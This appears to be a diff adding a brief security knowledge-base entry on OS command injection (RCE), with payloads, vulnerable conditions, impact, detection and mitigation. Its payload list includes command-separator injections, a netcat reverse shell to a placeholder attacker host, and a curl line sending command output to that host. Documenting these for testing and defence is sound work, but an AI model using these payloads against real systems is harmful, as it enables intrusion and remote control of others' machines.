@@ -1,0 +1,12 @@
+Skill: RCE (Remote Code Execution)
+Category: Infrastructure/Web
+Payloads:
+  - `; id`
+  - `$(whoami)`
+  - `| nc -e /bin/sh attacker.com 4444`
+  - `curl http://attacker.com/$(whoami)`
+Conditions: Unsafe execution of system commands using user-provided input (e.g., `exec()`, `system()`, `os.popen()`).
+Impact: Full system compromise, lateral movement, data exfiltration.
+Detection: Injecting command separators and observing behavioral changes (timing, OAST interaction, or direct output).
+Mitigation: Avoid direct system command execution. Use safe APIs, implement strict allowlists, and run in low-privilege environments.
+References: OWASP Top 10.
